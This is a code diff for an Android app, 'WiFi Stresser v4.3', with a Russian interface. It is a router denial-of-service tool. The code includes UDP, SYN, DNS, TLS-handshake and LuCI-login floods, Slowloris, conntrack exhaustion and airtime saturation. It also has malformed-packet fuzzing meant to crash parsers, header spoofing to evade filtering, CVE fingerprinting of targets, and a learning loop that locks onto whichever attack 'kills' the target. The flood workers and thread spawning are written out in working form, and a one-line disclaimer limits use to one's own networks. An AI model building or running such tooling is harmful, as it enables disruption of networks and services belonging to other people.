+            timer_text = f"⏱️ {'∞ Бесконечно' if self.duration == 0 else str(self.duration) + ' сек'}"
+
+        net_icon = "📶" if is_wifi else "🌐"
+        active_socks = len(self.sockets) if self.running else 0
+        if self.method in ["Hold", "Slowloris", "SlowBody", "Hold Aggressive"]:
+            stats_speed_text = f"🪝 {active_socks} сок · пик {self.peak_pps}"
+        else:
+            stats_speed_text = f"⚡ {self.pps} пак/с · пик {self.peak_pps}"
+
+        thread_controls = []
+        if self.smart_ml:
+            thread_controls.append(
+                ui.text(f"🧠 UDP потоки: {self.udp_threads} (подбирает АУР)", "bodySmall")
+            )
+            thread_controls.append(
+                ui.text(f"🧠 TCP потоки: {self.tcp_threads} (подбирает АУР)", "bodySmall")
+            )
+        else:
+            thread_controls.append(
+                ui.slider(
+                    value=float(self.udp_threads),
+                    on_change=lambda v: self._set_udp_threads(int(v)),
+                    minimum=16,
+                    maximum=1024,
+                    title=f"UDP потоки: {self.udp_threads}",
+                    steps=1008
+                )
+            )
+            thread_controls.append(
+                ui.slider(
+                    value=float(self.tcp_threads),
+                    on_change=lambda v: self._set_tcp_threads(int(v)),
+                    minimum=4,
+                    maximum=128,
+                    title=f"TCP потоки: {self.tcp_threads}",
+                    steps=124
+                )
+            )
+
+        aur_info = None
+        if self.smart_ml and self.running and self.bandit:
+            lock_txt = f" | 🔒 {self.locked_arm[1]}" if self.locked_arm else ""
+            aur_info = ui.text(
+                f"🧠 АУР: sw={self.switches_count} | {self.method}@{self.port}{lock_txt}",
+                "bodySmall"
+            )
+
+        card1 = ui.card([
+            ui.column([
+                ui.text(f"{net_icon} {ssid}", "titleMedium"),
+                ui.text(f"IP: {ip}", "bodyMedium"),
+                ui.row([
+                    ui.text(f"Shizuku: {'✅' if is_shizuku else '❌'}", "bodySmall"),
+                    ui.text(f"· Root: {'✅' if is_root else '❌'}", "bodySmall")
+                ], spacing=6)
+            ], spacing=4)
+        ])
+
+        card2 = ui.card([
+            ui.text("⚡ Пресеты", "titleSmall"),
+            ui.row([
+                ui.chip("TP-Link", selected=(self.active_preset == "Standart"), on_click=lambda: self._apply_preset("Standart")),
+                ui.chip("Keenetic 🛡️", selected=(self.active_preset == "Keenetic"), on_click=lambda: self._apply_preset("Keenetic")),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                ui.chip("Радиоэфир", selected=(self.active_preset == "Radio"), on_click=lambda: self._apply_preset("Radio")),
+                ui.chip("Max Stress 🔥", selected=(self.active_preset == "MaxStress"), on_click=lambda: self._apply_preset("MaxStress")),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                ui.chip("👴 Старое", selected=(self.active_preset == "OldHardware"), on_click=lambda: self._apply_preset("OldHardware")),
+                ui.chip("📡 5G", selected=(self.active_preset == "5G Router"), on_click=lambda: self._apply_preset("5G Router")),
+                ui.chip("💀 OpenWrt", selected=(self.active_preset == "OpenWrt Kill"), on_click=lambda: self._apply_preset("OpenWrt Kill")),
+            ], spacing=6, fill_max_width=True)
+        ])
+
+        card3 = ui.card([
+            ui.row([
+                ui.text("🔍 Диагностика", "titleSmall"),
+                ui.button("📖 Гайд", on_click=lambda: self.navigate("guide"), style="text")
+            ], fill_max_width=True),
+            ui.row([
+                ui.button("⚡ Пинг", on_click=self._test_gateway_reachability, style="outlined"),
+                ui.button("🔍 Порты", on_click=self._run_port_scan, style="outlined"),
+                ui.button("🔎 FP", on_click=self._run_fingerprint, style="outlined"),
+            ], spacing=6),
+            ui.text(self.ping_status, "bodySmall")
+        ])
+
+        card4 = ui.card(mode_cards)
+
+        card5_children = [
+            ui.row([
+                ui.text("Параметры", "titleMedium"),
+                ui.button("🎯 Авто-IP", on_click=self._auto_detect_gateway, style="text")
+            ], fill_max_width=True),
+            ui.text_field(
+                value=self.gateway,
+                on_change=lambda v: self._set_gateway(v),
+                label="Шлюз",
+                single_line=True,
+                fill_max_width=True
+            ),
+            ui.row([
+                ui.text_field(
+                    value=str(self.port),
+                    on_change=lambda v: self._set_port(v),
+                    label="Порт",
+                    single_line=True,
+                    fill_max_width=True
+                ),
+                ui.text_field(
+                    value=str(self.duration),
+                    on_change=lambda v: self._set_duration(v),
+                    label="Время (сек)",
+                    single_line=True,
+                    fill_max_width=True
+                )
+            ], spacing=8, fill_max_width=True),
+            ui.text("Быстрый выбор:", "bodySmall"),
+            ui.row([
+                self._duration_chip(ui, 15, "15с"),
+                self._duration_chip(ui, 30, "30с"),
+                self._duration_chip(ui, 60, "60с"),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._duration_chip(ui, 120, "2мин"),
+                self._duration_chip(ui, 300, "5мин"),
+                self._duration_chip(ui, 0, "∞"),
+            ], spacing=6, fill_max_width=True),
+        ]
+        card5_children.extend(thread_controls)
+        card5_children.append(
+            ui.switch(
+                checked=self.bypass_mode,
+                on_change=lambda v: self._set_bypass_mode(v),
+                title="🛡️ Bypass 4.0",
+                subtitle="Эмуляция смешанного трафика"
+            )
+        )
+        card5_children.append(
+            ui.switch(
+                checked=self.smart_ml,
+                on_change=lambda v: self._set_smart_ml(v),
+                title="🧠 АУР v4",
+                subtitle="Оконные reward, dwell 18с, lock-on-kill"
+            )
+        )
+        card5_children.append(
+            ui.switch(
+                checked=self.enable_fuzzing,
+                on_change=lambda v: self._set_fuzzing(v),
+                title="💥 Protocol Fuzzing",
+                subtitle="Malformed packets для краша парсеров"
+            )
+        )
+        card5_children.append(
+            ui.switch(
+                checked=self.throttle_ignore,
+                on_change=lambda v: self._set_throttle(v),
+                title="Игнор троттлинга (Turbo)",
+                subtitle="Макс. пакеты без пауз"
+            )
+        )
+        card5 = ui.card(card5_children)
+
+        card6 = ui.card([
+            ui.button(
+                "🚀 Запустить" if not self.running else "⏹ Остановить",
+                on_click=self._toggle_stress,
+                style="filled" if not self.running else "error",
+                fill_max_width=True
+            )
+        ])
+
+        stats_children = [
+            ui.row([
+                ui.text("📊 Статистика", "titleSmall"),
+                ui.text(stats_speed_text, "titleSmall")
+            ], fill_max_width=True),
+            ui.text(
+                f"HTTP {self.stats['http']} · CON {self.stats['connect']} · "
+                f"HOLD {self.stats['hold']} · UDP {self.stats['udp']} · UPnP {self.stats['upnp']} · "
+                f"DNS {self.stats['dns']} · SYN {self.stats['syn']} · QUIC {self.stats['quic']} · "
+                f"TLS {self.stats['tls']} · LuCI {self.stats['luci']} · CT {self.stats['ct']} · "
+                f"AIR {self.stats['air']} · FUZZ {self.stats['fuzz']}",
+                "bodySmall"
+            ),
+            ui.text(f"🩺 Живучесть: {self.vitality_status}", "bodySmall"),
+            ui.text(f"⏱️ Latency: {self.last_latency_ms:.0f}ms (baseline {self.baseline_svc.get(self.port, 25):.0f}ms)", "bodySmall"),
+            ui.text(timer_text, "bodyMedium"),
+            ui.wavy_progress(
+                progress=time_progress if (self.running and self.duration > 0) else (1.0 if self.running else 0.0)
+            ),
+            ui.text(
+                f"Активно: {self.method} ({len(self.threads)} потоков)"
+                if self.running else "Ожидание",
+                "bodySmall"
+            ),
+        ]
+        if aur_info is not None:
+            stats_children.append(aur_info)
+        card7 = ui.card(stats_children)
+
+        journal_children = [
+            ui.row([
+                ui.text("📋 Журнал", "titleSmall"),
+                ui.button("📤 Экспорт", on_click=self._export_audit_report, style="text"),
+                ui.button("Очистить", on_click=self._clear_logs, style="text")
+            ], fill_max_width=True),
+        ]
+        journal_children.extend(fp_lines)
+        journal_children.append(ui.text(log_content, "bodySmall"))
+        journal_children.append(
+            ui.button(
+                "🔎 Fingerprint Report",
+                on_click=lambda: self.navigate("fingerprint_report"),
+                style="outlined",
+                fill_max_width=True,
+                enabled=bool(self.cve_matches.get("vendor") or self.fingerprint_data)
+            )
+        )
+        card8 = ui.card(journal_children)
+
+        card9 = ui.card([
+            ui.button(
+                "💥 SUPER KILLER",
+                on_click=self._open_rickroll,
+                style="filled",
+                fill_max_width=True
+            )
+        ])
+
+        card10 = ui.card([
+            ui.text(
+                "⚠️ Только для аудита собственных сетей.",
+                "bodySmall"
+            )
+        ])
+
+        children = [card1, card2, card3, card4, card5, card6, card7, card8, card9, card10]
+
+        return ui.scaffold(
+            title="WiFi Stresser v4.3",
+            actions=[
+                ui.top_action("help", lambda: self.navigate("guide"))
+            ],
+            content=ui.column(children, padding=16, spacing=12)
+        )
+
+    def screen_fingerprint_report(self, ui, api, state):
+        children = [ui.card([
+            ui.text("🔎 Fingerprint Report", "titleMedium"),
+            ui.text(f"Цель: {self.gateway}", "bodySmall")
+        ])]
+        if self.fingerprint_data.get("http"):
+            h = self.fingerprint_data["http"]
+            children.append(ui.card([
+                ui.text("🌐 HTTP", "titleSmall"),
+                ui.text(f"Server: {h.get('server', '-')}", "bodySmall"),
+                ui.text(f"Title: {h.get('title', '-')}", "bodySmall"),
+            ]))
+        if self.fingerprint_data.get("ssh"):
+            children.append(ui.card([
+                ui.text("🔐 SSH", "titleSmall"),
+                ui.text(f"Banner: {self.fingerprint_data['ssh']['banner']}", "bodySmall")
+            ]))
+        if self.fingerprint_data.get("upnp"):
+            children.append(ui.card([
+                ui.text("🔌 UPnP", "titleSmall"),
+                ui.text(f"Server: {self.fingerprint_data['upnp']['server']}", "bodySmall"),
+            ]))
+        if self.cve_matches.get("vendor"):
+            cve_lines = [
+                ui.text(f"Vendor: {self.cve_matches['vendor']} ({self.cve_matches['model']})", "bodySmall"),
+                ui.text(f"CVE: {len(self.cve_matches['vulnerabilities'])}", "bodySmall")
+            ]
+            for v in self.cve_matches["vulnerabilities"]:
+                cve_lines.append(ui.text(f"• {v['id']} [{v['severity']}]", "bodySmall"))
+                cve_lines.append(ui.text(f"  {v['desc']} → {v['vector']}", "bodySmall"))
+            children.append(ui.card([ui.text("💀 CVE", "titleSmall"), *cve_lines]))
+        if self.bandit:
+            bandit_lines = []
+            for stat in self.bandit.get_arm_stats()[:12]:
+                port, method = stat["arm"]
+                marker = "→" if self.current_arm == stat["arm"] else " "
+                lock = "🔒" if self.locked_arm == stat["arm"] else ""
+                bandit_lines.append(ui.text(f"{marker}{lock} {port}/{method}: reward={stat['avg_reward']:.3f} pulls={stat['pulls']}", "bodySmall"))
+            children.append(ui.card([ui.text(f"🧠 Bandit (pulls: {self.bandit.total_pulls}, switches: {self.switches_count})", "titleSmall"), *bandit_lines]))
+        children.append(ui.card([ui.button("⬅️ Назад", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)]))
+        return ui.scaffold(title="Fingerprint", content=ui.column(children, padding=16, spacing=12))
+
+    def screen_benchmark_list(self, ui, api, state):
+        rows = []
+        for router in self.benchmark_routers:
+            name = router.get("name", "?")
+            ip = router.get("ip", "")
+            res = self.benchmark_results.get(ip, {})
+            status = "alive" if res.get("alive") else ("dead" if res else "not tested")
+            rows.append(ui.settings_row(
+                title=f"{name} ({ip})",
+                subtitle=status,
+                icon="router",
+                trailing=ui.icon_button("delete", lambda ip=ip: self._remove_benchmark_router(ip))
+            ))
+        bench_results_card = None
+        if self.benchmark_results:
+            result_lines = [ui.text("Результаты", "titleSmall")]
+            for res in sorted(self.benchmark_results.values(), key=lambda x: x.get("avg_latency", 9999)):
+                icon = "✅" if res["alive"] else "❌"
+                result_lines.append(ui.text(f"{icon} {res['name']}: {res['avg_latency']:.0f}ms", "bodySmall"))
+            bench_results_card = ui.card(result_lines)
+        children = [
+            ui.card([ui.text("📊 Benchmark", "titleMedium")]),
+            ui.card([ui.text("Роутеры", "titleSmall")] + (rows if rows else [ui.text("Нет", "bodySmall")])),
+            ui.card([
+                ui.text("Добавить", "titleSmall"),
+                ui.text_field(value=getattr(self, '_bench_new_name', ''),
+                             on_change=lambda v: setattr(self, '_bench_new_name', v),
+                             label="Имя", single_line=True, fill_max_width=True),
+                ui.text_field(value=getattr(self, '_bench_new_ip', ''),
+                             on_change=lambda v: setattr(self, '_bench_new_ip', v),
+                             label="IP", single_line=True, fill_max_width=True),
+                ui.button("Добавить", on_click=self._bench_add_new, style="filled", fill_max_width=True)
+            ]),
+            ui.card([
+                ui.button("🚀 Benchmark" if not self.benchmark_running else "...",
+                         on_click=self._start_benchmark,
+                         style="filled", fill_max_width=True,
+                         enabled=not self.benchmark_running and bool(self.benchmark_routers))
+            ]),
+            bench_results_card,
+            ui.card([ui.button("⬅️ Назад", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)])
+        ]
+        children = [c for c in children if c is not None]
+        return ui.scaffold(title="Benchmark", content=ui.column(children, padding=16, spacing=12))
+
+    def _bench_add_new(self):
+        name = getattr(self, '_bench_new_name', '')
+        ip = getattr(self, '_bench_new_ip', '')
+        if name and ip:
+            self._add_benchmark_router(name, ip)
+            self._bench_new_name = ''
+            self._bench_new_ip = ''
+            self.toast(f"✅ {name}")
+
+    def screen_preset_editor(self, ui, api, state):
+        rows = []
+        for preset in self.custom_presets:
+            rows.append(ui.settings_row(
+                title=preset["name"],
+                subtitle=f"{preset['method']} UDP:{preset.get('udp_threads', 256)}",
+                icon="settings",
+                on_click=lambda p=preset: self._edit_preset(p),
+                trailing=ui.icon_button("delete", lambda p=preset: self._delete_preset(p))
+            ))
+        children = [
+            ui.card([ui.text("Редактор пресетов", "titleMedium")]),
+            ui.card([ui.text("Существующие", "titleSmall")] + (rows if rows else [ui.text("Нет", "bodySmall")])),
+            ui.card([ui.button("Создать", on_click=self._create_new_preset, style="filled", fill_max_width=True)]),
+            ui.card([ui.button("⬅️ Назад", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)])
+        ]
+        return ui.scaffold(title="Пресеты", content=ui.column(children, padding=16, spacing=12))
+
+    def _create_new_preset(self):
+        new_preset = {"name": f"Custom {len(self.custom_presets) + 1}", "method": "UDP",
+                     "udp_threads": 256, "tcp_threads": 32, "bypass_mode": False, "port": 80}
+        self.custom_presets.append(new_preset)
+        self._save_custom_presets()
+        self._edit_preset(new_preset)
+
+    def _edit_preset(self, preset):
+        self._editing_preset = preset
+        self.navigate("preset_edit_form")
+
+    def _delete_preset(self, preset):
+        self.custom_presets = [p for p in self.custom_presets if p["name"] != preset["name"]]
+        self._save_custom_presets()
+        self.toast(f"Удалён: {preset['name']}")
+        self.refresh()
+
+    def screen_preset_edit_form(self, ui, api, state):
+        preset = getattr(self, '_editing_preset', None)
+        if not preset:
+            return ui.scaffold(title="Ошибка", content=ui.column([ui.text("Нет", "bodyMedium")]))
+        opts = ["UDP", "HTTP", "CONNECT", "Mixed", "SYN Flood", "mDNS", "SSDP", "QUIC", "UPnP XML", "DNS Flood",
+                "Hold Aggressive", "UPnP SOAP Flood", "DNS NXDOMAIN Flood", "5G API Flood", "DNS Recursive Storm",
+                "TLS Handshake", "LuCI Login Flood", "Conntrack Exhaustion", "Airtime Saturator"]
+        sel = opts.index(preset["method"]) if preset["method"] in opts else 0
+        def on_method_select(v):
+            val = v if isinstance(v, str) else opts[int(v)]
+            self._update_preset_field("method", val)
+        children = [
+            ui.card([ui.text(f"{preset['name']}", "titleMedium")]),
+            ui.card([
+                ui.text_field(value=preset["name"], on_change=lambda v: self._update_preset_field("name", v),
+                             label="Название", single_line=True, fill_max_width=True),
+                ui.dropdown(options=opts, selected=sel, on_select=on_method_select, label="Метод"),
+                ui.slider(value=float(preset.get("udp_threads", 256)),
+                         on_change=lambda v: self._update_preset_field("udp_threads", int(v)),
+                         minimum=16, maximum=1024, title=f"UDP: {preset.get('udp_threads', 256)}", steps=1008),
+                ui.slider(value=float(preset.get("tcp_threads", 32)),
+                         on_change=lambda v: self._update_preset_field("tcp_threads", int(v)),
+                         minimum=4, maximum=128, title=f"TCP: {preset.get('tcp_threads', 32)}", steps=124),
+                ui.text_field(value=str(preset.get("port", 80)),
+                             on_change=lambda v: self._update_preset_field("port", int(v) if v.isdigit() else 80),
+                             label="Порт", single_line=True, fill_max_width=True),
+                ui.switch(checked=preset.get("bypass_mode", False),
+                         on_change=lambda v: self._update_preset_field("bypass_mode", v),
+                         title="Bypass")
+            ]),
+            ui.card([ui.row([
+                ui.button("Сохранить", on_click=self._save_preset_edit, style="filled", fill_max_width=True),
+                ui.button("Отмена", on_click=lambda: self.navigate("preset_editor"), style="outlined", fill_max_width=True)
+            ], spacing=8, fill_max_width=True)])
+        ]
+        return ui.scaffold(title="Редактирование", content=ui.column(children, padding=16, spacing=12))
+
+    def _update_preset_field(self, field, value):
+        if hasattr(self, '_editing_preset'):
+            self._editing_preset[field] = value
+            self.refresh()
+
+    def _save_preset_edit(self):
+        if hasattr(self, '_editing_preset'):
+            for i, p in enumerate(self.custom_presets):
+                if p["name"] == self._editing_preset["name"]:
+                    self.custom_presets[i] = self._editing_preset
+                    break
+            self._save_custom_presets()
+            self.toast("Сохранено")
+            self.navigate("preset_editor")
+
+    def screen_guide(self, ui, api, state):
+        children = [
+            ui.card([ui.text("📖 Руководство v4.3", "titleMedium")]),
+            ui.card([ui.text("🧠 АУР v4", "titleMedium"),
+                    ui.text("Оконные reward: замер деградации сервиса против baseline из Scout. Dwell 18 сек на руку. Первый проход round-robin по всем рукам, потом exploit. Lock-on-kill при reward≥0.8 — эксплуатирует руку и наращивает потоки.", "bodySmall")]),
+            ui.card([ui.text("🔒 Новые убийцы", "titleMedium"),
+                    ui.text("TLS Handshake — жжёт CPU на крипто. LuCI Login Flood — crypt() на каждый логин. Conntrack Exhaustion — забивает таблицу NAT flows на WAN. Airtime Saturator — broadcast flood жрёт радиоэфир.", "bodySmall")]),
+            ui.card([ui.text("📈 Peak PPS", "titleMedium"),
+                    ui.text("Отчёт показывает пиковую скорость за сессию, не текущую. Turbo-режим (игнор троттлинга) убирает паузы и enlarges SO_SNDBUF.", "bodySmall")]),
+            ui.card([ui.button("⬅️ Назад", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)])
+        ]
+        return ui.scaffold(title="Гайд", content=ui.column(children, padding=16, spacing=12))
+
+    def screen_report(self, ui, api, state):
+        children = [
+            ui.card([ui.text("📋 Отчёт", "titleMedium")]),
+            ui.card([ui.text_field(value=self.generated_report_text, on_change=lambda v: None,
+                                  label="Отчёт", single_line=False, fill_max_width=True)]),
+            ui.card([ui.button("⬅️ Назад", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)])
+        ]
+        return ui.scaffold(title="Отчёт", content=ui.column(children, padding=16, spacing=12))
+
+    def screen_mixed_settings(self, ui, api, state):
+        l2_available = self.has_root or self.has_shizuku
+        children = [
+            ui.card([ui.text("Mixed", "titleMedium")]),
+            ui.card([
+                ui.text("TCP", "titleSmall"),
+                ui.switch(checked=self.mixed_connect, on_change=lambda v: self._set_mixed_setting("mixed_connect", v), title="TCP Connect"),
+                ui.switch(checked=self.mixed_http, on_change=lambda v: self._set_mixed_setting("mixed_http", v), title="HTTP Flood"),
+                ui.switch(checked=self.mixed_hold, on_change=lambda v: self._set_mixed_setting("mixed_hold", v), title="TCP Hold"),
+                ui.switch(checked=self.mixed_slowloris, on_change=lambda v: self._set_mixed_setting("mixed_slowloris", v), title="Slowloris"),
+                ui.switch(checked=self.mixed_slowbody, on_change=lambda v: self._set_mixed_setting("mixed_slowbody", v), title="SlowBody"),
+                ui.switch(checked=self.mixed_syn, on_change=lambda v: self._set_mixed_setting("mixed_syn", v), title="SYN Flood"),
+                ui.switch(checked=self.mixed_api, on_change=lambda v: self._set_mixed_setting("mixed_api", v), title="5G API Flood"),
+                ui.switch(checked=self.mixed_tls, on_change=lambda v: self._set_mixed_setting("mixed_tls", v), title="TLS Handshake"),
+                ui.switch(checked=self.mixed_luci, on_change=lambda v: self._set_mixed_setting("mixed_luci", v), title="LuCI Login Flood")
+            ]),
+            ui.card([
+                ui.text("UDP", "titleSmall"),
+                ui.switch(checked=self.mixed_udp, on_change=lambda v: self._set_mixed_setting("mixed_udp", v), title="UDP"),
+                ui.switch(checked=self.mixed_upnp, on_change=lambda v: self._set_mixed_setting("mixed_upnp", v), title="UPnP XML"),
+                ui.switch(checked=self.mixed_dns, on_change=lambda v: self._set_mixed_setting("mixed_dns", v), title="DNS Flood"),
+                ui.switch(checked=self.mixed_mdns, on_change=lambda v: self._set_mixed_setting("mixed_mdns", v), title="mDNS"),
+                ui.switch(checked=self.mixed_ssdp, on_change=lambda v: self._set_mixed_setting("mixed_ssdp", v), title="SSDP"),
+                ui.switch(checked=self.mixed_quic, on_change=lambda v: self._set_mixed_setting("mixed_quic", v), title="QUIC"),
+                ui.switch(checked=self.mixed_ct, on_change=lambda v: self._set_mixed_setting("mixed_ct", v), title="Conntrack Exhaustion"),
+                ui.switch(checked=self.mixed_air, on_change=lambda v: self._set_mixed_setting("mixed_air", v), title="Airtime Saturator"),
+                ui.switch(checked=self.mixed_icmp and l2_available, on_change=lambda v: self._set_mixed_setting("mixed_icmp", v) if l2_available else None, title="ICMP Flood", subtitle="Shizuku", enabled=l2_available),
+                ui.switch(checked=self.mixed_l2 and l2_available, on_change=lambda v: self._set_mixed_setting("mixed_l2", v) if l2_available else None, title="L2 Wi-Fi Scan", subtitle="Shizuku", enabled=l2_available)
+            ]),
+            ui.card([ui.button("Сохранить", on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)]),
+            ui.card([ui.text(f"TCP: {len(self._get_mixed_tcp_methods())} · UDP: {len(self._get_mixed_udp_methods())}", "bodyMedium")])
+        ]
+        return ui.scaffold(title="Mixed", content=ui.column(children, padding=16, spacing=12))
+
+    def _open_mixed_settings(self):
+        self.navigate("mixed_settings")
+
+    def _set_mixed_setting(self, key, value):
+        val = bool(value)
+        attr_map = {
+            "mixed_udp": "mixed_udp", "mixed_connect": "mixed_connect",
+            "mixed_http": "mixed_http", "mixed_hold": "mixed_hold",
+            "mixed_slowloris": "mixed_slowloris", "mixed_slowbody": "mixed_slowbody",
+            "mixed_upnp": "mixed_upnp", "mixed_dns": "mixed_dns",
+            "mixed_l2": "mixed_l2", "mixed_syn": "mixed_syn",
+            "mixed_icmp": "mixed_icmp", "mixed_mdns": "mixed_mdns",
+            "mixed_ssdp": "mixed_ssdp", "mixed_quic": "mixed_quic",
+            "mixed_api": "mixed_api", "mixed_tls": "mixed_tls",
+            "mixed_luci": "mixed_luci", "mixed_ct": "mixed_ct",
+            "mixed_air": "mixed_air"
+        }
+        if key in attr_map:
+            setattr(self, attr_map[key], val)
+            self.set_setting(key, val)
+            self.refresh()
+
+    def _set_method(self, method):
+        alias = {"TLS Handshake": "TLS Handshake", "LuCI Login": "LuCI Login Flood",
+                 "Conntrack": "Conntrack Exhaustion", "Airtime": "Airtime Saturator",
+                 "5G API": "5G API Flood"}
+        method = alias.get(method, method)
+        if method == "L2 (Root)" and not (self.has_root or self.has_shizuku):
+            self.toast("❌ Нужен Root/Shizuku!")
+            return
+        self.method = method
+        self.set_setting("method", method)
+        self.refresh()
+
+    def _set_gateway(self, value):
+        self.gateway = value.strip()
+        self.set_setting("gateway", self.gateway)
+
+    def _set_port(self, value):
+        try:
+            p = int(value)
+            if 1 <= p <= 65535:
+                self.port = p
+                self.set_setting("port", self.port)
+        except Exception:
+            pass
+
+    def _set_udp_threads(self, value):
+        self.udp_threads = max(16, min(1024, int(value)))
+        self.set_setting("udp_threads", self.udp_threads)
+        self.refresh()
+
+    def _set_tcp_threads(self, value):
+        self.tcp_threads = max(4, min(128, int(value)))
+        self.set_setting("tcp_threads", self.tcp_threads)
+        self.refresh()
+
+    def _set_duration(self, value):
+        try:
+            d = int(value)
+            if d >= 0:
+                self.duration = d
+                self.set_setting("duration", self.duration)
+                self.refresh()
+        except Exception:
+            pass
+
+    def _set_throttle(self, value):
+        self.throttle_ignore = bool(value)
+        self.set_setting("throttle_ignore", self.throttle_ignore)
+        self.refresh()
+
+    def _set_bypass_mode(self, value):
+        self.bypass_mode = bool(value)
+        self.set_setting("bypass_mode", self.bypass_mode)
+        self.refresh()
+
+    def _set_smart_ml(self, value):
+        self.smart_ml = bool(value)
+        self.set_setting("smart_ml", self.smart_ml)
+        if self.smart_ml:
+            self._log("🧠 АУР v4 включен", "ML")
+            self.toast("🧠 АУР v4 активирован")
+        self.refresh()
+
+    def _set_fuzzing(self, value):
+        self.enable_fuzzing = bool(value)
+        self.set_setting("enable_fuzzing", self.enable_fuzzing)
+        self.refresh()
+
+    def _get_evasion_request_parts(self):
+        if not self.bypass_mode:
+            req = f"GET / HTTP/1.1\r\nHost: {self.gateway}\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n".encode()
+            return [req]
+        method = random.choice(["GET", "POST", "HEAD"])
+        base_path = random.choice(HTTP_PATHS)
+        path = f"{base_path}?_nc={random.randint(10000, 99999)}&t={int(time.time())}"
+        fake_ip = f"192.168.1.{random.randint(2, 254)}"
+        ua = generate_random_user_agent()
+        header_pool = [
+            f"X-Forwarded-For: {fake_ip}", f"Client-IP: {fake_ip}", f"X-Real-IP: {fake_ip}",
+            "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            "Accept-Language: ru-RU,ru;q=0.9,en-US;q=0.8",
+            "Cache-Control: no-cache, no-store, must-revalidate",
+            "Pragma: no-cache",
+            f"Cookie: session_id={os.urandom(8).hex()}",
+            "Sec-CH-UA-Mobile: ?0",
+            "Connection: close"
+        ]
+        random.shuffle(header_pool)
+        part1 = f"{method} {path} HTTP/1.1\r\nHost: {self.gateway}\r\nUser-Agent: {ua}\r\n".encode()
+        part2 = ("\r\n".join(header_pool) + "\r\n\r\n").encode()
+        return [part1, part2]
+
+    def _toggle_stress(self):
+        if self.running:
+            self._stop_stress()
+        else:
+            self._start_stress()
+
+    def _start_stress(self):
+        if self.running:
+            return
+        if self.smart_ml and not self.scout_results and not self.scout_phase:
+            self._log("🧠 АУР v4: Fingerprint + Scout + baseline", "SCOUT")
+            self._run_fingerprint()
+            def wait_and_start():
+                while self._is_fingerprinting:
+                    time.sleep(0.2)
+                self._run_scout_phase()
+                while self.scout_phase:
+                    time.sleep(0.2)
+                if not self.running:
+                    self._start_stress_actual()
+            threading.Thread(target=wait_and_start, daemon=True).start()
+            return
+        self._start_stress_actual()
+
+    def _start_stress_actual(self):
+        if self.running:
+            return
+        if self.method == "L2 (Root)" and not (self.has_root or self.has_shizuku):
+            self.toast("❌ Нужен Root/Shizuku!")
+            return
+        self.running = True
+        self.stop_flag = False
+        self.time_left = self.duration
+        self.pps = 0
+        self.peak_pps = 0
+        self.vitality_status = "Замер..."
+        self.switches_count = 0
+        self.locked_arm = None
+        with self.error_lock:
+            self.recent_errors = 0
+            self.recent_successes = 0
+            self._resource_errors_flag = False
+        with self.stats_lock:
+            self.stats = self._fresh_stats()
+        self.threads = []
+        self.sockets = []
+        threading.Thread(target=self._ui_and_timer_loop, daemon=True).start()
+        threading.Thread(target=self._vitality_monitor_loop, daemon=True).start()
+        if self.smart_ml and self.bandit:
+            threading.Thread(target=self._bandit_decision_loop, daemon=True).start()
+        if self.method == "Mixed":
+            tcp_methods = self._get_mixed_tcp_methods()
+            udp_methods = self._get_mixed_udp_methods()
+            if not tcp_methods and not udp_methods:
+                self.toast("❌ Выбери хотя бы одну атаку!")
+                self._stop_stress()
+                return
+            self._log(f"▶️ Mixed TCP:{self.tcp_threads} UDP:{self.udp_threads}", "OK")
+            if tcp_methods:
+                threading.Thread(target=self._spawn_workers_async, args=(self._mixed_tcp_worker, self.tcp_threads), daemon=True).start()
+            if udp_methods:
+                threading.Thread(target=self._spawn_workers_async, args=(self._mixed_udp_worker, self.udp_threads), daemon=True).start()
+            self.toast(f"✅ Mixed ({self.tcp_threads}+{self.udp_threads})")
+        else:
+            worker = self._method_map().get(self.method, self._udp_worker)
+            is_tcp_single = self.method in ["CONNECT", "HTTP", "Hold", "Slowloris", "SlowBody", "SYN Flood",
+                                            "Hold Aggressive", "5G API Flood", "TLS Handshake", "LuCI Login Flood"]
+            threads_to_spawn = self.tcp_threads if is_tcp_single else self.udp_threads
+            self._log(f"▶️ {self.method} ({threads_to_spawn})", "OK")
+            threading.Thread(target=self._spawn_workers_async, args=(worker, threads_to_spawn), daemon=True).start()
+            self.toast(f"✅ {self.method} ({threads_to_spawn})")
+        self.refresh()
+
+    def _spawn_workers_async(self, worker, target_count):
+        for i in range(target_count):
+            if self.stop_flag:
+                break
+            try:
+                t = threading.Thread(target=worker, args=(i,), daemon=True)
+                t.start()
+                self.threads.append(t)
+            except Exception as e:
+                self._record_error("Spawn", e)
+                break
+            if i % 30 == 0:
+                time.sleep(0.002)
+
+    def _stop_stress(self):
+        if not self.running and not self.stop_flag:
+            return
+        self.stop_flag = True
+        self.running = False
+        self.scout_phase = False
+        self.pps = 0
+        self._log(f"⏹ Остановка. Пик: {self.peak_pps} pps", "INFO")
+        def cleanup_worker():
+            with self.sockets_lock:
+                for sock in list(self.sockets):
+                    self._safe_close_socket(sock)
+                self.sockets.clear()
+            self.threads.clear()
+            self.refresh()
+        threading.Thread(target=cleanup_worker, daemon=True).start()
+        self.refresh()
+        self.toast("⏹ Остановлено")
+
+    def _udp_worker(self, idx):
+        target = (self.gateway, self.port)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("UDP_Init", e)
+            return
+        local_sent = 0
+        batch_size = 120 if self.throttle_ignore else 30
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    if self.enable_fuzzing and random.random() < 0.15:
+                        pkt = build_malformed_dns()
+                        is_fuzz = True
+                    elif self.bypass_mode or self.port == 53:
+                        pkt = random.choice([build_random_dns_query(), JUNK_PAYLOADS[0]])
+                        is_fuzz = False
+                    else:
+                        pkt = random.choice(JUNK_PAYLOADS)
+                        is_fuzz = False
+                    try:
+                        sock.sendto(pkt, target)
+                        local_sent += 1
+                        if is_fuzz:
+                            with self.stats_lock:
